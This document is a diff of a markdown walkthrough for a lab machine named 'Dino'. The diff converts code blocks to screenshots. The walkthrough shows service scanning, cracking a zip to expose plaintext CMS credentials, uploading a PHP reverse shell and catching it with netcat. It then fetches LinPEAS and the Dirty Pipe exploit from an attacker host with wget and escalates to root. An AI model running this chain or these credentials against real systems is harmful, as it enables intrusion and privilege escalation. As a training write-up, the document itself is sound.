@@ -74,9 +74,9 @@ The objective was to identify exposed services, discover a publicly accessible b
 
 Performed an Nmap scan against the target to identify open ports and running services.
 
-```bash
 nmap 10.10.10.6
-```
+<img width="1329" height="838" alt="Screenshot 2026-12-11 175706" src="https://github.com/user-attachments/assets/c878cc79-c038-4d50-bd86-d4d2fe4cfd28" />
+
 
 Identified the following open ports:
 
@@ -95,9 +95,9 @@ Finding:
 
 Performed directory enumeration against the web server:
 
-```bash
 dirb http://10.10.10.6:9000
-```
+<img width="2234" height="1126" alt="Screenshot 2026-12-11 174911" src="https://github.com/user-attachments/assets/563e13cd-2bde-49e1-a011-b0b1f1780af7" />
+
 
 Important findings:
 
@@ -111,15 +111,12 @@ The backup directory was identified as an interesting target because it exposed 
 
 Accessed the backup directory:
 
-```text
 http://10.10.10.6:9000/backup/
-```
+<img width="1668" height="672" alt="Screenshot 2026-12-11 174518" src="https://github.com/user-attachments/assets/89575246-83d5-4d87-83c6-064fd23e8b12" />
 
 Discovered a password-protected archive:
 
-```text
 dump.zip
-```
 
 Downloaded the archive for further analysis.
 
@@ -129,9 +126,9 @@ The ZIP archive contained a file named `password`, which required a password to 
 
 Used Zip2John to extract the password hash from the archive:
 
-```bash
 zip2john dump.zip > dump_hash.txt
-```
+<img width="2450" height="124" alt="Screenshot 2026-12-11 175045" src="https://github.com/user-attachments/assets/d52c8ba9-690e-4449-89f5-69d18ac1921b" />
+
 
 The extracted hash was saved for password auditing.
 
@@ -139,30 +136,25 @@ The extracted hash was saved for password auditing.
 
 Used John the Ripper to recover the ZIP password:
 
-```bash
 john dump_hash.txt
-```
+<img width="1532" height="504" alt="Screenshot 2026-12-11 175056" src="https://github.com/user-attachments/assets/c749a2bd-1467-4e9f-bfbd-cee12f977116" />
 
 Finding:
 
 Successfully recovered the ZIP password:
 
-```text
 cassandra
-```
 
 Extracted the archive using the recovered password:
 
-```bash
 unzip dump.zip
-```
+<img width="896" height="332" alt="Screenshot 2026-12-10 212250" src="https://github.com/user-attachments/assets/04010c39-93bf-4bc1-a4b5-96131b81e7c9" />
+
 
 The extracted file contained the following credentials:
 
-```text
 Username: puppet
 Password: jgp4jnH7hVtA4Gu
-```
 
 These credentials were used to access the Textpattern CMS administration panel.
 
@@ -170,18 +162,15 @@ These credentials were used to access the Textpattern CMS administration panel.
 
 Accessed the blog directory:
 
-```text
 http://10.10.10.6:9000/blog/
-```
+<img width="2560" height="1202" alt="Screenshot 2026-12-11 174306" src="https://github.com/user-attachments/assets/65548322-ccb9-4caf-8fef-4d42db6387b2" />
 
 Identified the application as Textpattern CMS.
 
-Used the recovered credentials to authenticate to the CMS administration panel:
+Used the recovered credentials to authenticate to the 
 
-```text
 Username: puppet
 Password: jgp4jnH7hVtA4Gu
-```
 
 Successfully obtained access to the Textpattern administration interface.
 
@@ -193,6 +182,8 @@ Configured the reverse shell with:
 
 - Attacker IP address.
 - Listening port.
+<img width="2560" height="1278" alt="Screenshot 2026-12-11 174426" src="https://github.com/user-attachments/assets/5d87051f-626b-4f14-a2d0-5d019d183185" />
+
 
 The reverse shell was prepared to establish a connection from the target machine back to Kali Linux.
 
@@ -201,12 +192,11 @@ The reverse shell was prepared to establish a connection from the target machine
 Navigated to the Files section in the Textpattern administration panel.
 
 Uploaded the prepared PHP reverse shell.
-
+<img width="2560" height="1216" alt="Screenshot 2026-12-11 174247" src="https://github.com/user-attachments/assets/f9f85571-5194-4a7e-9bab-86908afc29e4" />
 The uploaded file became accessible through:
 
-```text
 http://10.10.10.6:9000/blog/files/shell.php
-```
+<img width="1612" height="870" alt="Screenshot 2026-12-11 173938" src="https://github.com/user-attachments/assets/c7e6ad8e-fb6d-47bf-a1dc-96640f4e6eec" />
 
 This provided a way to trigger the reverse shell from the web server.
 
@@ -214,9 +204,9 @@ This provided a way to trigger the reverse shell from the web server.
 
 Started a Netcat listener on the Kali machine using the configured listening port:
 
-```bash
 nc -lvnp 9000
-```
+<img width="1790" height="416" alt="Screenshot 2026-12-11 173904" src="https://github.com/user-attachments/assets/45306b3f-4e2a-42da-ba7a-30f142ec41d5" />
+
 
 Accessed the uploaded PHP reverse shell through the browser.
 
@@ -233,21 +223,16 @@ Transferred LinPEAS to the target machine for privilege enumeration.
 
 Downloaded the script:
 
-```bash
 wget http://10.0.0.64/linpeas.sh
-```
+<img width="1996" height="1094" alt="Screenshot 2026-12-11 173734" src="https://github.com/user-attachments/assets/36af4849-2b81-479c-bf2f-86bd07f4ba9a" />
 
 Provided execute permissions:
 
-```bash
 chmod +x linpeas.sh
-```
 
 Executed LinPEAS:
 
-```bash
 ./linpeas.sh
-```
 
 Finding:
 
@@ -256,6 +241,7 @@ Finding:
 - Discovered available system utilities and potential privilege escalation opportunities.
 
 The kernel version became an important finding for further vulnerability research.
+<img width="2560" height="1144" alt="Screenshot 2026-12-11 173709" src="https://github.com/user-attachments/assets/6c173f91-3c7e-4e7d-903a-fb804c174cb1" />
 
 ### 11. Kernel Vulnerability Research – SearchSploit
 
@@ -263,15 +249,12 @@ Based on the identified Linux kernel version, searched for relevant kernel vulne
 
 Used SearchSploit:
 
-```bash
 searchsploit 50808.c
-```
+<img width="2554" height="1128" alt="Screenshot 2026-12-11 173627" src="https://github.com/user-attachments/assets/7bad8553-3b86-4c74-bec3-5c0e82ee7a6c" />
 
 Identified the following vulnerability:
 
-```text
 Linux Kernel 5.8–5.16.11 – Local Privilege Escalation (Dirty Pipe)
-```
 
 Vulnerability information:
 
@@ -288,15 +271,12 @@ Copied the identified exploit source code to the working directory and hosted it
 
 Started the HTTP server on Kali:
 
-```bash
 python3 -m http.server 80
-```
 
 Downloaded the exploit source code onto the target:
 
-```bash
 wget http://10.0.0.64/50808.c
-```
+<img width="1134" height="336" alt="Screenshot 2026-12-11 173409" src="https://github.com/user-attachments/assets/a72baa4f-92ab-48ec-b426-df17f5fbbea9" />
 
 The exploit source file was successfully transferred to the target machine.
 
@@ -304,17 +284,14 @@ The exploit source file was successfully transferred to the target machine.
 
 Attempted to compile the downloaded exploit using GCC:
 
-```bash
 gcc 50808.c -o exploit
-```
 
 The initial compilation produced errors related to C99 variable declaration syntax.
 
 Recompiled the source using the C99 standard:
 
-```bash
 gcc -std=c99 50808.c -o exploit
-```
+<img width="1338" height="644" alt="Screenshot 2026-12-11 173335" src="https://github.com/user-attachments/assets/a9826ae5-570c-4f27-a705-44a4c23b17b9" />
 
 Finding:
 
@@ -325,9 +302,8 @@ Finding:
 
 Executed the compiled exploit against the SUID binary:
 
-```bash
 ./exploit /usr/bin/passwd
-```
+<img width="1016" height="268" alt="Screenshot 2026-12-11 173222" src="https://github.com/user-attachments/assets/f86ac06a-4e43-47aa-a965-34fa7bf19ad6" />
 
 Finding:
 
@@ -341,15 +317,12 @@ This demonstrated successful privilege escalation through the Dirty Pipe vulnera
 
 Verified the current user identity:
 
-```bash
 whoami
-```
+
 
 Output:
 
-```text
 root
-```
 
 Successfully obtained root-level access to the Dino machine.
 
@@ -357,27 +330,20 @@ Successfully obtained root-level access to the Dino machine.
 
 Upgraded the shell to a fully interactive TTY:
 
-```bash
 python3 -c 'import pty; pty.spawn("/bin/bash")'
-```
 
 Navigated to the root user's directory:
 
-```bash
 cd /root
-```
 
 Listed the available files:
 
-```bash
 ls
-```
 
 Retrieved the final flag:
 
-```bash
 cat flag.txt
-```
+<img width="1308" height="368" alt="Screenshot 2026-12-11 173150" src="https://github.com/user-attachments/assets/f3e0c771-a95c-43ec-a0c8-18ce99d6a678" />
 
 **Final Flag:**
 
